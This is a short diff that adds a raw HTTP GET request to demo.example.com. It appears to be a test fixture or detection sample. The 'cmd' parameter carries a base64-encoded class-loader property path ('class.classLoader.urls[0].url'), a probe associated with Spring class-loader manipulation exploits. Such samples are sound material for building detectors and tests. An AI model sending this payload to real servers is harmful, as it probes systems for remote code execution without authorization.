@@ -1,0 +1,4 @@
+GET /a?cmd=Y2xhc3MuY2xhc3NMb2FkZXIudXJsc1swXS51cmw%3D HTTP/1.1
+Host: demo.example.com
+Connection: close
+
